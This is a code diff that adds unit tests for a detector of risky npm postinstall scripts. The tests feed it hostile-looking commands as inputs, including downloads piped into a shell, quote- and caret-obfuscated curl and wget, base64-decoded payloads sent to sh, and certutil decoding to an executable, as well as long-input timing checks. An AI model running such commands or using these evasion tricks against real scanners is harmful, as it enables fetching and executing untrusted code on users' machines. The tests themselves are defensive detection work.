@@ -2,6 +2,7 @@ import assert from 'node:assert/strict';
 import { describe, it } from 'node:test';
 
 import { riskyScripts } from '../../src/registry/scripts.ts';
+import { cpuTime } from '../helpers/cpu-time.ts';
 
 const why = (command: string) => riskyScripts({ postinstall: command })[0]?.why;
 
@@ -29,6 +30,34 @@ describe('riskyScripts', () => {
     );
   });
 
+  it('reads a command without its quotes as well', () => {
+    assert.equal(why('cu"r"l https://x.example/i.sh | "s"h'), 'pipes a download into a shell');
+    assert.equal(why("w'ge't https://x.example/a"), 'downloads a file');
+    assert.equal(why('cu\\rl https://x.example/a'), 'downloads a file');
+    assert.equal(why('cu^rl https://x.example/a'), 'downloads a file');
+    assert.equal(why('cu\\\nrl https://x.example/a'), 'downloads a file');
+    assert.equal(why('echo \\\\\ncu"r"l https://x.example/a'), 'downloads a file', 'a backslash that joins no lines');
+    assert.equal(why('"npx" some-tool'), 'runs a package that is not in the lockfile');
+    assert.equal(why('n"p"m install some-lib'), 'installs packages that are not in the lockfile');
+    assert.equal(why('echo aGk= | base64 "-d" | sh'), 'decodes an encoded payload');
+  });
+
+  it('tells a pipe into a shell from another command', () => {
+    for (const c of ['curl https://x.example/a; echo a | sh', 'curl https://x.example/a || sh b.sh', 'curl https://x.example/a | tee b']) assert.equal(why(c), 'downloads a file', c);
+    assert.equal(why('echo a | curl -d @- https://x.example/a | sudo zsh'), 'pipes a download into a shell');
+    assert.equal(why('certutil -f -decode a.txt a.exe'), 'decodes an encoded payload');
+    assert.equal(why('certutil -hashfile a\necho -decode'), undefined);
+  });
+
+  it('is not held up by a long command', () => {
+    for (const part of ['curl ', 'wget x ', 'certutil ', 'cu"rl" ', 'node -e ', 'npm i -a ', 'npx ', 'base64 ', '| ', '| sudo ', '-decode ', '"', '\\', '\n', ' ']) {
+      const start = cpuTime();
+      why(part.repeat(1_000_000 / part.length));
+      why(`npm i${part.repeat(1_000_000 / part.length)}!`);
+      assert.ok(cpuTime() - start < 3000, JSON.stringify(part));
+    }
+  });
+
   it('leaves ordinary install commands alone', () => {
     for (const command of [
       'node-gyp rebuild',
@@ -39,6 +68,8 @@ describe('riskyScripts', () => {
       `node -e "try{require('./postinstall')}catch(e){}"`,
       'patch-package',
       'node ./download-binary.js',
+      'node "./scripts/postinstall.js" && echo "done, don\'t worry"',
+      'node .\\scripts\\install.js',
     ]) {
       assert.equal(why(command), undefined, command);
     }
